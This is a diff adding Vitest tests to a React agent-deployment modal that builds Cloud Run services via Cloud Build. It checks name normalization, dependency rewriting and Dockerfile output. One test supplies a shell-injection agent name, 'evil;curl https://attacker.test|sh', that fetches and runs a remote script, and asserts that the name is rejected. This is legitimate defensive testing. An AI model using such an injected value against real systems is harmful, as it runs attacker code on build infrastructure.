@@ -17,6 +17,7 @@
 import React from 'react';
 import { render, screen, waitFor, fireEvent } from '@testing-library/react';
 import { describe, it, expect, vi, beforeEach } from 'vitest';
+import JSZip from 'jszip';
 import AgentDeploymentModal from './AgentDeploymentModal';
 import { getReasoningEngineDeployScript } from './deploymentScripts';
 import * as api from '../../services/apiService';
@@ -170,5 +171,108 @@ describe('AgentDeploymentModal & deploymentScripts', () => {
     expect(script).not.toContain('env_vars.append(key)');
     expect(script).toContain('for existing in agent_engines.list():');
     expect(script).toContain('agent_engines.update(');
+  });
+
+  it('normalizes starter template underscores to hyphens for Cloud Run, strips google-antigravity, upgrades deps, and emits ASGI uvicorn Dockerfile', async () => {
+    vi.mocked(api.getProjectIamPolicy).mockResolvedValue({ bindings: [] });
+    vi.mocked(api.uploadFileToGcs).mockResolvedValue({});
+    vi.mocked(api.createCloudBuild).mockResolvedValue({
+      metadata: { build: { id: 'build-cloud-run-123' } },
+    });
+
+    const props = {
+      ...defaultProps,
+      agentName: 'GCP_Logs_Reader',
+      files: [
+        {
+          name: 'agent.py',
+          content: 'from google.adk.agents import Agent\nroot_agent = Agent(name="GCP_Logs_Reader")\n# to_a2a(',
+        },
+        {
+          name: 'requirements.txt',
+          content: 'google-antigravity==0.1.3\nmcp\n',
+        },
+      ],
+    };
+
+    render(<AgentDeploymentModal {...props} />);
+
+    await waitFor(() => {
+      expect(api.listBuckets).toHaveBeenCalledWith('ge2-no-vpc-sc');
+    });
+
+    const deployBtn = screen.getByRole('button', { name: /Launch Build & Deploy/i });
+    fireEvent.click(deployBtn);
+
+    await waitFor(() => {
+      expect(api.uploadFileToGcs).toHaveBeenCalledTimes(1);
+      expect(api.createCloudBuild).toHaveBeenCalledTimes(1);
+    });
+
+    // Verify Cloud Build config uses normalized Cloud Run service name (hyphens, not underscores)
+    const buildConfig = vi.mocked(api.createCloudBuild).mock.calls[0][1] as {
+      steps: Array<{ name: string; args: string[] }>;
+    };
+    const dockerBuildStep = buildConfig.steps[0];
+    expect(dockerBuildStep.args.join(' ')).toContain(
+      'us-central1-docker.pkg.dev/ge2-no-vpc-sc/cloud-run-source-deploy/gcp-logs-reader'
+    );
+    const gcloudStep = buildConfig.steps[2];
+    expect(gcloudStep.args.join(' ')).toContain('gcloud run deploy gcp-logs-reader');
+
+    // Inspect uploaded zip contents directly (FileReader avoids jsdom File.arrayBuffer gap)
+    const uploadedFile = vi.mocked(api.uploadFileToGcs).mock.calls[0][2] as File;
+    const arrayBuffer = await new Promise<ArrayBuffer>((resolve, reject) => {
+      const reader = new FileReader();
+      reader.onload = () => resolve(reader.result as ArrayBuffer);
+      reader.onerror = () => reject(reader.error);
+      reader.readAsArrayBuffer(uploadedFile);
+    });
+    const zip = await JSZip.loadAsync(arrayBuffer);
+
+    const reqs = await zip.file('requirements.txt')?.async('string');
+    expect(reqs).not.toContain('google-antigravity');
+    expect(reqs).not.toContain('google-adk[eval]>=0.1.0');
+    expect(reqs).toContain('google-adk[eval]>=2.15.0,<3.0.0');
+    expect(reqs).toContain('mcp>=2.3.0');
+    expect(reqs).toContain('a2a-sdk>=1.3.1');
+
+    const dockerfile = await zip.file('Dockerfile')?.async('string');
+    expect(dockerfile).toContain('FROM python:3.12-slim');
+    expect(dockerfile).toContain('CMD ["uvicorn", "main:app", "--host", "0.0.0.0", "--port", "8080"]');
+    expect(dockerfile).not.toContain('gunicorn');
+  });
+
+  it('rejects hostile shell-injection agent names before uploading or triggering Cloud Build', async () => {
+    vi.mocked(api.getProjectIamPolicy).mockResolvedValue({ bindings: [] });
+
+    const props = {
+      ...defaultProps,
+      agentName: 'evil;curl https://attacker.test|sh',
+      files: [
+        {
+          name: 'agent.py',
+          content: 'from google.adk.agents import Agent\nroot_agent = Agent(name="x")\n# to_a2a(',
+        },
+        { name: 'requirements.txt', content: 'google-adk[eval]>=2.15.0,<3.0.0\n' },
+      ],
+    };
+
+    render(<AgentDeploymentModal {...props} />);
+
+    await waitFor(() => {
+      expect(api.listBuckets).toHaveBeenCalledWith('ge2-no-vpc-sc');
+    });
+
+    const deployBtn = screen.getByRole('button', { name: /Launch Build & Deploy/i });
+    fireEvent.click(deployBtn);
+
+    await waitFor(() => {
+      expect(
+        screen.getAllByText(/not a valid Google Cloud resource name/i).length
+      ).toBeGreaterThan(0);
+    });
+    expect(api.uploadFileToGcs).not.toHaveBeenCalled();
+    expect(api.createCloudBuild).not.toHaveBeenCalled();
   });
 });
